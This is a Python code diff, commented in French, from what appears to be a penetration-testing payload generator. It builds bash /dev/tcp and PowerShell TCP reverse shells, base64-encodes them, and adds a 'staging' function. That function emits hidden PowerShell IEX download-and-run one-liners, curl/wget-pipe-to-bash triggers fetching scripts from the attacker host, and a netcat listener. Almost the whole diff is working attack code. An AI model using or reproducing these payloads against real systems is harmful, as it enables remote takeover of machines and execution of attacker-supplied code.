@@ -32,20 +32,33 @@ def detect_lhost() -> str:
         return ""
 
 
-def build_shells(lhost: str, lport: int) -> list[dict]:
+def _check(lhost: str, lport: int) -> int:
     ipaddress.ip_address(lhost)           # refuse tout ce qui n'est pas une IP
     lport = int(lport)
     if not 0 < lport < 65536:
         raise ValueError("Port invalide")
+    return lport
 
-    bash = f"bash -i >& /dev/tcp/{lhost}/{lport} 0>&1"
-    ps = (
+
+def bash_payload(lhost: str, lport: int) -> str:
+    return f"bash -i >& /dev/tcp/{lhost}/{lport} 0>&1"
+
+
+def powershell_payload(lhost: str, lport: int) -> str:
+    return (
         f"$c=New-Object Net.Sockets.TCPClient('{lhost}',{lport});$s=$c.GetStream();"
         "[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){"
         "$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$o=(iex $d 2>&1|Out-String);"
         "$o2=$o+'PS '+(pwd).Path+'> ';$sb=([Text.Encoding]::ASCII).GetBytes($o2);"
         "$s.Write($sb,0,$sb.Length);$s.Flush()};$c.Close()"
     )
+
+
+def build_shells(lhost: str, lport: int) -> list[dict]:
+    lport = _check(lhost, lport)
+
+    bash = bash_payload(lhost, lport)
+    ps = powershell_payload(lhost, lport)
     ps_b64 = base64.b64encode(ps.encode("utf-16le")).decode()
     bash_b64 = base64.b64encode(bash.encode()).decode()
 
@@ -69,3 +82,46 @@ def build_shells(lhost: str, lport: int) -> list[dict]:
          "cmd": "python3 -c 'import pty;pty.spawn(\"/bin/bash\")'  # puis Ctrl+Z, "
                 "stty raw -echo; fg, export TERM=xterm"},
     ]
+
+
+def staging(lhost: str, lport: int, os_name: str = "linux", http_port: int = 8000) -> dict:
+    """Chaîne « serve payload → trigger → catch » prête à monter en une fois.
+
+    Renvoie `{os, filename, content, url, trigger, listener}` :
+    - `content` : le script à déposer dans le dossier servi (`rev.sh` ou `rev.ps1`) ;
+    - `url` : l'URL de staging (http://LHOST:PORT/<fichier>) ;
+    - `trigger` : le one-liner à exécuter **sur la cible** pour télécharger et lancer
+      le payload (plusieurs variantes selon les outils présents) ;
+    - `listener` : la commande du catcher (netcat), pour mémoire.
+    """
+    lport = _check(lhost, lport)
+    http_port = int(http_port)
+    if not 0 < http_port < 65536:
+        raise ValueError("Port HTTP invalide")
+    if http_port == lport:
+        raise ValueError("Le port HTTP et le port du listener doivent être différents")
+    base = f"http://{lhost}:{http_port}"
+    if str(os_name).lower().startswith("win"):
+        filename = "rev.ps1"
+        content = powershell_payload(lhost, lport) + "\n"
+        url = f"{base}/{filename}"
+        trigger = [
+            {"name": "PowerShell (IEX en mémoire)",
+             "cmd": f"powershell -nop -w hidden -c \"IEX(New-Object Net.WebClient).DownloadString('{url}')\""},
+            {"name": "PowerShell (téléchargé puis lancé)",
+             "cmd": f"powershell -nop -w hidden -c \"(New-Object Net.WebClient).DownloadFile('{url}',"
+                    f"\\\"$env:TEMP\\rev.ps1\\\");. $env:TEMP\\rev.ps1\""},
+        ]
+        listener = f"nc -lvnp {lport}"
+    else:
+        filename = "rev.sh"
+        content = "#!/bin/sh\n" + bash_payload(lhost, lport) + "\n"
+        url = f"{base}/{filename}"
+        trigger = [
+            {"name": "curl", "cmd": f"curl -s {url} | bash"},
+            {"name": "wget", "cmd": f"wget -qO- {url} | bash"},
+        ]
+        listener = f"nc -lvnp {lport}"
+    return {"os": "windows" if str(os_name).lower().startswith("win") else "linux",
+            "filename": filename, "content": content, "url": url,
+            "trigger": trigger, "listener": listener}
